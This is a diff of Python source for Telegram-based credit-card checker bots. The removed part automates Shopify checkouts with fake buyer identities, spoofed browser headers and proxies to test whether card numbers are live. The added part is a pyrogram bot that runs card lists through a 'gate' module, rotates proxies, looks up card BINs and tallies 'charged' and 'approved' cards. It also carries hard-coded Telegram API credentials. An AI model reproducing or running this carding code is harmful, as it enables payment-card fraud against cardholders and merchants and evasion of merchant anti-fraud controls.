@@ -1,712 +1,1510 @@
-# -*- coding: utf-8 -*-
-# ╔══════════════════════════════════════════════════════╗
-# ║  HORUS BOT v5.1 — Panel + Telegram Bot Runner        ║
-# ║  + proxy auto-fallback                                ║
-# ║  + verbose cart.js diagnostics                        ║
-# ╚══════════════════════════════════════════════════════╝
-import os, sys, json, time, threading, random, re, html as _html
-import uuid
-from datetime import datetime
-from urllib.parse import urlparse
+import asyncio
+import aiohttp
+import pycountry
+import time
+import signal
+import sys
+import re
+import json
+import os
+import requests as _req
+from datetime import datetime, timezone
+from concurrent.futures import ThreadPoolExecutor
+from typing import Dict, List
+from pyrogram import Client, filters
+from pyrogram.enums import ParseMode
+from pyrogram.types import (
+    Message,
+    InlineKeyboardMarkup,
+    InlineKeyboardButton,
+    CallbackQuery,
+    InputMediaDocument,
+    InputMediaVideo,
+    InputMediaPhoto,
+    InputMediaAudio,
+)
 
-try:
-    from curl_cffi import requests as _curl_requests
-    _CURL_OK = True
-except ImportError:
-    _curl_requests = None; _CURL_OK = False
+from gate import (
+    process_card,
+    get_user_proxies,
+    add_user_proxy,
+    remove_user_proxy,
+    clear_user_proxies,
+)
 
-try:
-    from selenium import webdriver
-    from selenium.webdriver.chrome.options import Options as ChromeOptions
-    _SELENIUM_OK = True
-except ImportError:
-    _SELENIUM_OK = False
 
-import requests as _plain_requests
-from flask import Flask, request, jsonify, render_template_string
+API_ID       = 26774159
+API_HASH     = "f1206f51848bee565852527197bc3c81"
+BOT_TOKEN    = "BOT_TOKEN"
+ADMIN_ID     = 8274894175
+LOG_GROUP_ID = -1003747564615
+MAX_CARDS    = 1000
 
-BASE_DIR = os.path.dirname(os.path.abspath(__file__))
-CFG_FILE = os.path.join(BASE_DIR, "config.json")
-DATA_DIR = os.path.join(BASE_DIR, "data")
-RES_DIR  = os.path.join(BASE_DIR, "results")
-os.makedirs(DATA_DIR, exist_ok=True); os.makedirs(RES_DIR, exist_ok=True)
+SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
+USERS_FILE = os.path.join(SCRIPT_DIR, "users.json")
+STATS_FILE = os.path.join(SCRIPT_DIR, "stats.json")
 
-def _f(name): return os.path.join(DATA_DIR, name)
-CARDS_FILE = _f("cards.txt")
-PROXIES_FILE = _f("proxies.txt")
+TG_API_BASE = f"https://api.telegram.org/bot{BOT_TOKEN}"
 
-# ─── config ───
-def load_cfg():
-    if os.path.exists(CFG_FILE):
-        try: return json.load(open(CFG_FILE, encoding="utf-8"))
-        except Exception: pass
-    return {"bot_token":"", "chat_id":"", "target":"https://obliphica.com"}
+app = Client(
+    "jio_checker_bot",
+    api_id=API_ID,
+    api_hash=API_HASH,
+    bot_token=BOT_TOKEN,
+)
 
-def save_cfg(c):
-    json.dump(c, open(CFG_FILE, "w", encoding="utf-8"), indent=2, ensure_ascii=False)
+COOLDOWN_SECONDS  = 30
+MCHK_MAX          = 5
+user_last_chk:  Dict[int, float]      = {}
+user_last_mchk: Dict[int, float]      = {}
+active_txt:     Dict[int, bool]       = {}
+stop_txt:       Dict[int, bool]       = {}
+pending_txt:    Dict[int, List[str]]  = {}
+pending_pool:   Dict[int, list]       = {}
 
-def read_lines(path):
-    if not os.path.exists(path): return []
-    return [l.strip() for l in open(path, encoding="utf-8") if l.strip()]
+executor   = ThreadPoolExecutor(max_workers=5)
+stats_lock = asyncio.Lock()
 
-def append_line(path, line):
-    with open(path, "a", encoding="utf-8") as f:
-        f.write(line.strip() + "\n")
+MYPROXY_PAGE_SIZE = 50
 
-def write_lines(path, lines):
-    with open(path, "w", encoding="utf-8") as f:
-        for l in lines: f.write(l.strip() + "\n")
+NO_PROXY_MSG = (
+    "<b>❌ You need to add proxies first.\n"
+    "Use /addproxy IP:PORT:USER:PASS to add proxies.\n"
+    "Note: Add Multiple Proxy For Better Result.</b>"
+)
 
-# ─── Telegram API ───
-def tg(token, method, **params):
+NOT_APPROVED_MSG = (
+    "<b>❌ This command is for approved users only.\n"
+    "Contact admin to get access.</b>"
+)
+
+
+def _ensure_file(path, default):
+    if os.path.exists(path):
+        return
     try:
-        r = _plain_requests.post(f"https://api.telegram.org/bot{token}/{method}",
-                                 json=params, timeout=60)
-        return r.json()
+        os.makedirs(os.path.dirname(os.path.abspath(path)), exist_ok=True)
+        with open(path, "w", encoding="utf-8") as f:
+            json.dump(default, f, indent=2)
+        print(f"[INIT] created {path}", flush=True)
+    except Exception as e:
+        print(f"[INIT] failed to create {path}: {e}", flush=True)
+
+
+_ensure_file(USERS_FILE, {})
+_ensure_file(STATS_FILE, {
+    "charged": 0, "approved": 0, "declined": 0,
+    "tds": 0, "error": 0, "total_checked": 0,
+})
+
+
+async def _tg_api(method: str, payload: dict, timeout: int = 10):
+    try:
+        async with aiohttp.ClientSession() as session:
+            async with session.post(
+                f"{TG_API_BASE}/{method}",
+                json=payload,
+                timeout=aiohttp.ClientTimeout(total=timeout),
+            ) as resp:
+                data = await resp.json()
+                return data
     except Exception as e:
         return {"ok": False, "description": str(e)}
 
-def tg_send(token, chat_id, text, kb=None, parse="HTML"):
-    p = {"chat_id": chat_id, "text": text, "parse_mode": parse}
-    if kb: p["reply_markup"] = kb
-    return tg(token, "sendMessage", **p)
 
-def tg_edit(token, chat_id, msg_id, text, kb=None):
-    p = {"chat_id": chat_id, "message_id": msg_id, "text": text, "parse_mode": "HTML"}
-    if kb: p["reply_markup"] = kb
-    return tg(token, "editMessageText", **p)
+async def _tg_send(chat_id, text: str, disable_preview: bool = True):
+    payload = {
+        "chat_id": chat_id,
+        "text": text,
+        "parse_mode": "HTML",
+        "disable_web_page_preview": disable_preview,
+    }
+    return await _tg_api("sendMessage", payload)
 
-ICON = {"CHARGED":"✅","CCN_LIVE":"💳","APPROVED":"🟢","DECLINED":"❌","PENDING":"⏳",
-        "CAPTCHA":"🤖","GATEWAY_UNAVAILABLE":"🚫","ERROR":"⚠️"}
 
-CCN_LIVE_CODES = {"INSUFFICIENT_FUNDS","INSUFFICIENT_FUND","INVALID_CVC","INCORRECT_CVC",
-    "CVV_FAIL","INVALID_CVV","CVV_ERROR","EXPIRED_CARD","INVALID_EXPIRY",
-    "PAYMENTS_CREDIT_CARD_BASE_INSUFFICIENT_FUNDS","PAYMENTS_CREDIT_CARD_BASE_INVALID_CVC",
-    "PAYMENTS_CREDIT_CARD_BASE_EXPIRED"}
-APPROVAL_CODES = {"PAYMENTS_CREDIT_CARD_BASE_INSUFFICIENT_FUNDS","PAYMENTS_CREDIT_CARD_BASE_INVALID_CVC",
-    "PAYMENTS_CREDIT_CARD_BASE_EXPIRED"}
-SITE_SKIP = {"BUYER_IDENTITY_CURRENCY_NOT_SUPPORTED_BY_SHOP","PAYMENTS_PROPOSED_GATEWAY_UNAVAILABLE",
-    "PAYMENTS_INVALID_GATEWAY_FOR_DEVELOPMENT_STORE","DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE",
-    "DELIVERY_NO_DELIVERY_STRATEGY_AVAILABLE_FOR_MERCHANDISE_LINE","REQUIRED_ARTIFACTS_UNAVAILABLE"}
+async def _tg_delete(chat_id, message_id: int):
+    return await _tg_api("deleteMessage", {"chat_id": chat_id, "message_id": message_id})
 
-_UA_POOL = [
-    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36',
-    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36',
-    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36',
-    'Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36',
-]
-_CH_UA = ['"Chromium";v="136", "Google Chrome";v="136", "Not.A/Brand";v="99"',
-          '"Not?A_Brand";v="99", "Google Chrome";v="133", "Chromium";v="133"',
-          '"Google Chrome";v="131", "Chromium";v="131", "Not_A Brand";v="24"']
-_CH_PLAT = ['"Windows"', '"macOS"', '"Linux"']
 
-def _rand_ua(): return random.choice(_UA_POOL)
-def _rand_ch(): return random.choice(_CH_UA)
-def _rand_pl(): return random.choice(_CH_PLAT)
+async def _test_chat(chat_id, label):
+    text = f"<b>Bot Up ✓ ({label})</b>"
+    resp = await _tg_send(chat_id, text)
+    if not resp.get("ok"):
+        print(f"[TEST] {label}: FAILED -> {resp.get('description')}")
+        return
+    msg_id = resp.get("result", {}).get("message_id")
+    print(f"[TEST] {label}: Bot Up sent OK, msg id={msg_id}")
 
-_SUBMIT_QUERY = (
-    "mutation SubmitForCompletion($input:NegotiationInput!,$attemptToken:String!,$metafields:[MetafieldInput!],"
-    "$postPurchaseInquiryResult:PostPurchaseInquiryResultCode,$analytics:AnalyticsInput){"
-    "submitForCompletion(input:$input attemptToken:$attemptToken metafields:$metafields "
-    "postPurchaseInquiryResult:$postPurchaseInquiryResult analytics:$analytics){"
-    "...on SubmitSuccess{receipt{...ReceiptDetails __typename}__typename}"
-    "...on SubmitAlreadyAccepted{receipt{...ReceiptDetails __typename}__typename}"
-    "...on SubmitFailed{reason __typename}"
-    "...on SubmitRejected{errors{...on NegotiationError{code localizedMessage __typename}__typename}__typename}"
-    "...on Throttled{pollAfter pollUrl queueToken __typename}"
-    "...on CheckpointDenied{redirectUrl __typename}"
-    "...on SubmittedForCompletion{receipt{...ReceiptDetails __typename}__typename}__typename}}"
-    "fragment ReceiptDetails on Receipt{"
-    "...on ProcessedReceipt{id token __typename}...on ProcessingReceipt{id pollDelay __typename}"
-    "...on ActionRequiredReceipt{id __typename}"
-    "...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated __typename}__typename}__typename}__typename}"
-)
-_POLL_QUERY = (
-    "query PollForReceipt($receiptId:ID!,$sessionToken:String!){"
-    "receipt(receiptId:$receiptId,sessionInput:{sessionToken:$sessionToken}){...ReceiptDetails __typename}}"
-    "fragment ReceiptDetails on Receipt{"
-    "...on ProcessedReceipt{id token redirectUrl orderIdentity{buyerIdentifier id __typename}__typename}"
-    "...on ProcessingReceipt{id pollDelay __typename}"
-    "...on ActionRequiredReceipt{id action{...on CompletePaymentChallenge{offsiteRedirect url __typename}__typename}__typename}"
-    "...on FailedReceipt{id processingError{...on PaymentFailed{code messageUntranslated hasOffsitePaymentMethod __typename}__typename}__typename}__typename}"
-)
+    async def _delete_later():
+        await asyncio.sleep(3)
+        del_resp = await _tg_delete(chat_id, msg_id)
+        if del_resp.get("ok"):
+            print(f"[TEST] {label}: test message deleted")
+        else:
+            print(f"[TEST] {label}: delete failed -> {del_resp.get('description')}")
 
-def find_between(s, a, b):
+    asyncio.create_task(_delete_later())
+
+
+def is_approved(user_id: int) -> bool:
+    data  = load_users()
+    entry = data.get(str(user_id), {})
+    return bool(entry.get("approved", False)) or user_id == ADMIN_ID
+
+
+def format_elapsed(seconds: float) -> str:
+    s = int(seconds)
+    if s < 60:
+        return f"{s}s"
+    m, s = divmod(s, 60)
+    return f"{m}m {s}s"
+
+
+def stop_kb(uid: int) -> InlineKeyboardMarkup:
+    return InlineKeyboardMarkup([[
+        InlineKeyboardButton("⏹ Stop", callback_data=f"stop_txt:{uid}"),
+    ]])
+
+
+def load_stats() -> dict:
+    if not os.path.exists(STATS_FILE):
+        return {"charged": 0, "approved": 0, "declined": 0, "tds": 0, "error": 0, "total_checked": 0}
     try:
-        i = s.find(a)
-        if i == -1: return ""
-        i += len(a); j = s.find(b, i)
-        return s[i:j] if j != -1 else ""
-    except Exception: return ""
+        with open(STATS_FILE, "r") as f:
+            return json.load(f)
+    except Exception:
+        return {"charged": 0, "approved": 0, "declined": 0, "tds": 0, "error": 0, "total_checked": 0}
 
-class _Http:
-    def __init__(self, proxy=None):
-        self._curl = self._req = None
-        self.proxy = proxy
-        if _CURL_OK:
-            try:
-                kw = {"impersonate": "chrome136"}
-                if proxy: kw["proxies"] = {"http": proxy, "https": proxy}
-                self._curl = _curl_requests.Session(**kw); self._curl.verify = False
-            except Exception as e:
-                print(f"[HTTP] curl init failed: {e}")
-                self._curl = None
-        if self._curl is None:
-            self._req = _plain_requests.Session(); self._req.verify = False
-            if proxy: self._req.proxies = {"http": proxy, "https": proxy}
-        self._http = self._curl or self._req
-    @property
-    def cookies(self): return getattr(self._http, "cookies", {})
-    def get(self, url, **kw): kw.setdefault("timeout", 30); return self._http.get(url, **kw)
-    def post(self, url, **kw): kw.setdefault("timeout", 30); return self._http.post(url, **kw)
 
-class Checker:
-    def __init__(self, base_url, proxy=None, verbose=False, log_cb=None):
-        self.base_url = base_url.rstrip("/")
-        self.proxy = proxy
-        self.verbose = verbose
-        self.log_cb = log_cb or (lambda m: None)
-        self.http = _Http(proxy); self.session = self.http
-        self.headers = {"accept":"*/*","accept-language":"en-US,en;q=0.9","priority":"u=1, i",
-            "sec-ch-ua":_rand_ch(),"sec-ch-ua-mobile":"?0","sec-ch-ua-platform":_rand_pl(),
-            "sec-fetch-dest":"empty","sec-fetch-mode":"cors","sec-fetch-site":"same-origin",
-            "user-agent":_rand_ua()}
-        self.checkout_id = self.variant_id = self.product_id = None
-        self.product_title = self.product_price = self.checkout_url = None
-        self._checkout_html_from_start = self.session_token = self.signature = self.stable_id = None
-        self.queue_token = self.client_id = self.visit_token = self.shop_id = self.cart_token = None
-        self.payment_method_identifier = self.checkpoint_data = self.delivery_line_stable_id = None
-        self.requires_shipping = True
-        self.graphql_base = self.build_id = self.pci_build_hash = None
-        self._last_responses = []
-    def _log(self, m):
-        self.log_cb(m)
-        if self.verbose: print(f"[*] {m}")
+def save_stats(data: dict):
+    with open(STATS_FILE, "w") as f:
+        json.dump(data, f, indent=2)
 
-    def addr(self):
-        fn = random.choice(["James","Mary","Robert","Patricia","John","Jennifer","Michael","Linda","David","Susan"])
-        ln = random.choice(["Smith","Jones","Taylor","Brown","Williams","Wilson","Johnson","Davies","Miller","Davis"])
-        st = f"{random.randint(100,9999)} {random.choice(['Maple St','Oak Ave','Washington Blvd','Lakeview Dr','Park Way','Broadway','Elm St'])}"
-        c, s, z = random.choice([("Ketchikan","AK","99901"),("Los Angeles","CA","90001"),("New York","NY","10001"),
-            ("Houston","TX","77001"),("Miami","FL","33101"),("Chicago","IL","60601")])
-        return {"firstName":fn,"lastName":ln,"address1":st,"city":c,"zoneCode":s,"postalCode":z,
-                "countryCode":"US","phone":f"+1703{random.randint(210,999)}{random.randint(1000,9999)}",
-                "company":"".join(random.choices("abcdefghijklmnopqrstuvwxyz", k=5))}
 
-    def init_session(self):
-        self._log("STEP 1 — /cart.js")
-        try:
-            r = self.session.get(f"{self.base_url}/cart.js", headers=self.headers)
-            self._log(f"cart.js status={r.status_code} body={r.text[:150]}")
-            if r.status_code not in (200, 302): return False
-        except Exception as e:
-            self._log(f"init_session err: {e}"); return False
-        ck = self.session.cookies
-        self.client_id = ck.get("_shopify_y") or str(uuid.uuid4())
-        self.visit_token = ck.get("_shopify_s") or str(uuid.uuid4())
-        try: cd = r.json() if r.status_code == 200 else {}
-        except Exception: cd = {}
-        self.cart_token = cd.get("token","") or ""
+async def update_stats(charged: int = 0, approved: int = 0, declined: int = 0, tds: int = 0, error: int = 0):
+    async with stats_lock:
+        data = load_stats()
+        data["charged"]       = data.get("charged",       0) + charged
+        data["approved"]      = data.get("approved",      0) + approved
+        data["declined"]      = data.get("declined",      0) + declined
+        data["tds"]           = data.get("tds",           0) + tds
+        data["error"]         = data.get("error",         0) + error
+        data["total_checked"] = data.get("total_checked", 0) + charged + approved + declined + tds + error
+        save_stats(data)
+
+
+async def send_log(client: Client, status: str, user_id: int, first_name: str):
+    text = (
+        f"<b>{status}\n"
+        f"User: {first_name}\n"
+        f"GateW: Paytm 11₹</b>"
+    )
+    resp = await _tg_send(LOG_GROUP_ID, text)
+    if not resp.get("ok"):
+        print(f"[LOG] Failed: {resp.get('description')}")
+
+
+def load_users() -> dict:
+    if not os.path.exists(USERS_FILE):
+        return {}
+    try:
+        with open(USERS_FILE, "r") as f:
+            return json.load(f)
+    except Exception:
+        return {}
+
+
+def save_users(data: dict):
+    with open(USERS_FILE, "w") as f:
+        json.dump(data, f, indent=2)
+
+
+def register_user(user_id: int, username: str = "", first_name: str = ""):
+    data = load_users()
+    uid  = str(user_id)
+    if uid not in data:
+        data[uid] = {
+            "user_id":    user_id,
+            "username":   username,
+            "first_name": first_name,
+            "joined":     datetime.now(timezone.utc).isoformat(),
+            "approved":   False,
+        }
+        save_users(data)
+    else:
+        changed = False
+        if username   and data[uid].get("username")   != username:
+            data[uid]["username"]   = username;  changed = True
+        if first_name and data[uid].get("first_name") != first_name:
+            data[uid]["first_name"] = first_name; changed = True
+        if changed:
+            save_users(data)
+
+
+def get_all_users() -> list:
+    return [v["user_id"] for v in load_users().values()]
+
+
+def _get_first_name(user_id: int) -> str:
+    data  = load_users()
+    entry = data.get(str(user_id), {})
+    return entry.get("first_name") or entry.get("username") or str(user_id)
+
+
+def shutdown(signum, frame):
+    print("\n[BOT] Shutting down...")
+    executor.shutdown(wait=False)
+    sys.exit(0)
+
+
+signal.signal(signal.SIGINT,  shutdown)
+signal.signal(signal.SIGTERM, shutdown)
+
+
+def mask_ip(ip: str) -> str:
+    if not ip or ip == "N/A":
+        return "N/A"
+    parts  = ip.split(".")
+    masked = []
+    for part in parts:
+        if len(part) == 1:
+            masked.append("x")
+        elif len(part) == 2:
+            masked.append(part[0] + "x")
+        else:
+            mid = len(part) // 2
+            masked.append(part[:mid] + "x" + part[mid + 1:])
+    return ".".join(masked)
+
+
+def _proxy_label(raw: str) -> str:
+    if not raw:
+        return "N/A"
+    try:
+        p = raw.split(":")
+        return f"{p[0]}:{p[1]}" if len(p) >= 2 else raw[:40]
+    except Exception:
+        return "N/A"
+
+
+def _is_dead_proxy(msg: str, ip: str, proxy_used) -> bool:
+    if not proxy_used:
+        return False
+    if ip in ("N/A", "", None):
         return True
+    low = (msg or "").lower()
+    kws = (
+        "proxyerror", "connecttimeout", "unable to connect to proxy",
+        "proxy error", "proxy connection", "max retries exceeded",
+    )
+    return any(kw in low for kw in kws)
 
-    def cheapest(self):
-        self._log("STEP 3 — cheapest product")
-        try:
-            r = self.session.get(f"{self.base_url}/products.json", headers=self.headers)
-            prods = r.json().get("products", [])
-            best = None; best_p = None; mp = float("inf")
-            for p in prods:
-                for v in p["variants"]:
-                    if v.get("available"):
-                        pr = float(v["price"])
-                        if pr < mp: mp = pr; best = v; best_p = p; self.product_id = p["id"]
-            if best:
-                self.variant_id = best["id"]; self.product_price = best.get("price")
-                self.product_title = best_p.get("title","") if best_p else ""
-                return True
-            return False
-        except Exception as e:
-            self._log(f"cheapest err: {e}"); return False
 
-    def add_cart(self):
-        self._log("STEP 4 — cart/add.js")
-        url = f"{self.base_url}/cart/add.js"
-        h = self.headers.copy()
-        h["content-type"] = "application/x-www-form-urlencoded; charset=UTF-8"
-        h["accept"] = "application/json, text/javascript, */*; q=0.01"
-        h["x-requested-with"] = "XMLHttpRequest"
-        h["origin"] = self.base_url; h["referer"] = f"{self.base_url}/cart"
-        data = {"id": self.variant_id, "quantity": 1, "form_type": "product", "utf8": "✓"}
-        try: r = self.session.post(url, data=data, headers=h)
-        except Exception as e:
-            self._log(f"cart exception: {e}"); return False
-        self._log(f"cart/add status={r.status_code} body={r.text[:200]}")
-        if r.status_code == 200:
-            try: self.cart_token = r.json().get("cart_token", self.cart_token) or self.cart_token
-            except Exception: pass
-            return True
+async def _notify_dead_proxy(client, chat_id, uid, proxy_used, reply_to=None) -> bool:
+    if not proxy_used:
         return False
-
-    def start_checkout(self):
-        self._log("STEP 9 — start checkout")
-        url = f"{self.base_url}/cart"
-        h = self.headers.copy()
-        h.update({"accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-            "content-type":"application/x-www-form-urlencoded","cache-control":"max-age=0",
-            "origin":self.base_url,"referer":f"{self.base_url}/cart","priority":"u=0, i",
-            "sec-fetch-dest":"document","sec-fetch-mode":"navigate","sec-fetch-user":"?1",
-            "upgrade-insecure-requests":"1"})
-        data = f'updates%5B%5D=1&checkout=&cart_token={self.cart_token or ""}'
-        r = self.session.post(url, data=data, headers=h)
-        self.checkout_url = r.url; self._checkout_html_from_start = r.text
-        m = re.search(r"/checkouts/(?:cn/)?([a-zA-Z0-9]+)", self.checkout_url)
-        if m: self.checkout_id = m.group(1); return True
+    if not remove_user_proxy(uid, proxy_used):
         return False
+    remaining = len(get_user_proxies(uid))
+    try:
+        await client.send_message(
+            chat_id=chat_id,
+            text=(
+                f"<b>⚠️ Proxy dead — removed from your pool\n"
+                f"<code>{_proxy_label(proxy_used)}</code>\n"
+                f"Remaining proxies: <code>{remaining}</code></b>"
+            ),
+            parse_mode=ParseMode.HTML,
+            reply_to_message_id=reply_to,
+            disable_web_page_preview=True,
+        )
+    except Exception:
+        pass
+    return True
 
-    def extract_tokens(self):
-        self._log("STEP 10 — extract tokens")
-        html = self._checkout_html_from_start or ""
-        from_start = bool(html and "paymentMethodIdentifier" in html)
-        tries = 3
-        while not from_start and tries > 0:
-            tries -= 1; time.sleep(2.0)
-            if self.start_checkout():
-                html = self._checkout_html_from_start or ""
-                from_start = bool(html and "paymentMethodIdentifier" in html)
-        m = re.search(r'name="serialized-sessionToken"\s+content="&quot;([^"]+)&quot;"', html)
-        if m: self.session_token = m.group(1)
-        if not self.session_token:
-            for p in [r'"sessionToken"\s*:\s*"(AAEB[^"]+)"', r'(AAEB[A-Za-z0-9_\-]{30,})']:
-                m = re.search(p, html)
-                if m: self.session_token = m.group(1); break
-        for p in [r'"shopifyPaymentRequestIdentificationSignature"\s*:\s*"(eyJ[^"]+)"',
-                  r'"signature"\s*:\s*"(eyJ[^"]+)"',
-                  r'(eyJ[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+\.[A-Za-z0-9_\-]+)']:
-            m = re.search(p, html)
-            if m: self.signature = m.group(1); break
-        m = re.search(r'"stableId"\s*:\s*"([0-9a-f-]{36})"', html)
-        self.stable_id = m.group(1) if m else str(uuid.uuid4())
-        self.queue_token = find_between(html, 'queueToken&quot;:&quot;', '&quot;') or None
-        self.payment_method_identifier = find_between(html, 'paymentMethodIdentifier&quot;:&quot;', '&quot;') or None
-        cp = find_between(html, 'checkpointToken&quot;:&quot;', '&quot;') or find_between(html, 'captchaToken&quot;:&quot;', '&quot;')
-        self.checkpoint_data = {"token": cp} if cp else None
-        self.delivery_line_stable_id = find_between(html, 'deliveryLineStableId&quot;:&quot;', '&quot;') or None
-        m = re.search(r'deliveryMethodTypes&quot;:\[&quot;([^&]+)&quot;', html)
-        self.requires_shipping = (m.group(1) != "NONE") if m else ('requiresShipping&quot;:false' not in html)
-        m = re.search(r'"buildId"\s*:\s*"([a-f0-9]{40})"', html)
-        self.build_id = m.group(1) if m else "4663384ede457d59be87980de7797171b19f2a1b"
-        pm = re.search(r"checkout\.pci\.shopifyinc\.com/build/([a-f0-9]+)/", html)
-        self.pci_build_hash = pm.group(1) if pm else "a8e4a94"
-        parsed = urlparse(self.checkout_url)
-        self.graphql_base = f"{parsed.scheme}://{parsed.netloc}" if ("shopify.com" in parsed.netloc and "checkout." in parsed.netloc) else self.base_url
-        return bool(self.session_token)
 
-    def vault(self, cc):
-        parts = cc.strip().split("|")
-        if len(parts) != 4: return None
-        num, mo, yr, cvv = parts
-        a = self.addr()
-        url = "https://checkout.pci.shopifyinc.com/sessions"
-        h = {"accept":"application/json","accept-language":"en-US,en;q=0.9","content-type":"application/json",
-             "origin":"https://checkout.pci.shopifyinc.com","referer":f"https://checkout.pci.shopifyinc.com/build/{self.pci_build_hash}/number-ltr.html",
-             "sec-ch-ua":self.headers.get("sec-ch-ua",""),"sec-ch-ua-mobile":"?0",
-             "sec-ch-ua-platform":self.headers.get("sec-ch-ua-platform",""),
-             "sec-fetch-dest":"empty","sec-fetch-mode":"cors","sec-fetch-site":"same-origin",
-             "user-agent":self.headers.get("user-agent",""),"priority":"u=1, i"}
-        if self.signature: h["shopify-identification-signature"] = self.signature
-        p = {"credit_card":{"number":num.strip(),"month":int(mo.strip()),"year":int(yr.strip()),
-            "verification_value":cvv.strip(),"start_month":None,"start_year":None,"issue_number":"",
-            "name":f"{a['firstName']} {a['lastName']}"},
-            "payment_session_scope":urlparse(self.base_url).netloc}
-        try: r = self.session.post(url, json=p, headers=h)
-        except Exception as e:
-            self._log(f"vault err: {e}"); return None
-        if r.status_code in (200, 201):
-            try: return r.json().get("id")
-            except Exception: return None
-        self._log(f"vault HTTP {r.status_code}: {r.text[:200]}"); return None
+def fmt_msg(msg: str) -> str:
+    if not msg:
+        return ""
+    return msg.title()
 
-    def delivery(self, a, dest_changed=False):
-        sid = self.stable_id
-        line = {"selectedDeliveryStrategy":{"deliveryStrategyMatchingConditions":
-                {"estimatedTimeInTransit":{"any":True},"shipments":{"any":True}},"options":{}},
-                "targetMerchandiseLines":{"lines":[{"stableId":sid}]},
-                "deliveryMethodTypes":["SHIPPING"],"expectedTotalPrice":{"any":True},
-                "destinationChanged":dest_changed,
-                "destination":{"streetAddress":{"address1":a["address1"],"address2":"",
-                    "city":a["city"],"countryCode":a["countryCode"],"postalCode":a["postalCode"],
-                    "company":a.get("company",""),"firstName":a["firstName"],"lastName":a["lastName"],
-                    "zoneCode":a["zoneCode"],"phone":a["phone"]}}}
-        if not self.requires_shipping:
-            line["deliveryMethodTypes"] = ["NONE"]; line["destinationChanged"] = False
-            line.pop("destination", None)
-        if self.delivery_line_stable_id: line["stableId"] = self.delivery_line_stable_id
-        return {"deliveryLines":[line],"noDeliveryRequired":[],"useProgressiveRates":False,
-                "prefetchShippingRatesStrategy":None}
 
-    def gql_headers(self):
-        h = self.headers.copy()
-        h.update({"accept":"application/json","accept-language":"en-US,en;q=0.9","content-type":"application/json",
-            "origin":self.base_url,"priority":"u=1, i","referer":self.checkout_url or self.base_url,
-            "shopify-checkout-client":"checkout-web/1.0",
-            "shopify-checkout-source":f'id="{self.checkout_id}", type="cn"',
-            "x-checkout-one-session-token":self.session_token or "",
-            "x-checkout-web-deploy-stage":"production",
-            "x-checkout-web-server-handling":"fast","x-checkout-web-server-rendering":"yes",
-            "x-checkout-web-source-id":self.checkout_id or "",
-            "x-checkout-web-build-id":self.build_id or "4663384ede457d59be87980de7797171b19f2a1b"})
-        return h
+async def lookup_bin_details(bin_number, http_session):
+    try:
+        async with http_session.get(f"https://bins.antipublic.cc/bins/{bin_number[:6]}") as response:
+            req = await response.json()
+            return {
+                "brand":        req.get("brand")        or "Unknown",
+                "card_type":    req.get("type")         or "Unknown",
+                "level":        req.get("level")        or "Unknown",
+                "bank":         req.get("bank")         or "Unknown",
+                "country_name": req.get("country_name") or "Unknown",
+                "country_flag": req.get("country_flag") or "",
+            }
+    except Exception:
+        return {"brand": "Unknown", "card_type": "Unknown", "level": "Unknown",
+                "bank": "Unknown", "country_name": "Unknown", "country_flag": ""}
 
-    def submit_payload(self, sid, a):
-        email = f"{a['firstName'].lower()}{random.randint(10,99)}@gmail.com"
-        return {"query":_SUBMIT_QUERY,"operationName":"SubmitForCompletion",
-            "variables":{"attemptToken":f"{self.checkout_id}-{random.random()}","metafields":[],
-            "analytics":{"requestUrl":f"{self.base_url}/checkouts/cn/{self.checkout_id}","pageId":str(uuid.uuid4()).upper()},
-            "input":{"checkpointData":self.checkpoint_data,"sessionInput":{"sessionToken":self.session_token},
-                "queueToken":self.queue_token,"discounts":{"lines":[],"acceptUnexpectedDiscounts":True},
-                "delivery":self.delivery(a, False),
-                "merchandise":{"merchandiseLines":[{"stableId":self.stable_id,"quantity":{"items":{"value":1}},
-                    "expectedTotalPrice":{"any":True},
-                    "merchandise":{"productVariantReference":{
-                        "id":f"gid://shopify/ProductVariantMerchandise/{self.variant_id}",
-                        "variantId":f"gid://shopify/ProductVariant/{self.variant_id}",
-                        "properties":[],"sellingPlanId":None,"sellingPlanDigest":None}},
-                    "lineComponentsSource":None,"lineComponents":[]}]},
-                "payment":{"totalAmount":{"any":True},"paymentLines":[{
-                    "paymentMethod":{"directPaymentMethod":{
-                        "paymentMethodIdentifier":self.payment_method_identifier,"sessionId":sid,
-                        "billingAddress":{"streetAddress":{"address1":a["address1"],"address2":"",
-                            "city":a["city"],"countryCode":a["countryCode"],"postalCode":a["postalCode"],
-                            "company":a.get("company",""),"firstName":a["firstName"],"lastName":a["lastName"],
-                            "zoneCode":a["zoneCode"],"phone":a["phone"]}}}},
-                    "amount":{"any":True},"dueAt":None}],
-                    "billingAddress":{"streetAddress":{"address1":a["address1"],"address2":"",
-                        "city":a["city"],"countryCode":a["countryCode"],"postalCode":a["postalCode"],
-                        "company":a.get("company",""),"firstName":a["firstName"],"lastName":a["lastName"],
-                        "zoneCode":a["zoneCode"],"phone":a["phone"]}}},
-                "buyerIdentity":{"buyerIdentity":{"presentmentCurrency":"USD","countryCode":"US"},
-                    "contactInfoV2":{"emailOrSms":{"value":email,"emailOrSmsChanged":False}},
-                    "marketingConsent":[{"email":{"value":email}}],"shopPayOptInPhone":{"countryCode":"US"}},
-                "tip":{"tipLines":[]},"taxes":{"proposedAllocations":None,"proposedTotalAmount":{"any":True},
-                    "proposedTotalIncludedAmount":None,"proposedMixedStateTotalAmount":None,"proposedExemptions":[]},
-                "note":{"message":None,"customAttributes":[]},"localizationExtension":{"fields":[]},
-                "nonNegotiableTerms":None,
-                "scriptFingerprint":{"signature":None,"signatureUuid":None,"lineItemScriptChanges":[],
-                    "paymentScriptChanges":[],"shippingScriptChanges":[]},
-                "optionalDuties":{"buyerRefusesDuties":False}}}}
 
-    def poll(self, rid, tries=12, delay=0.6):
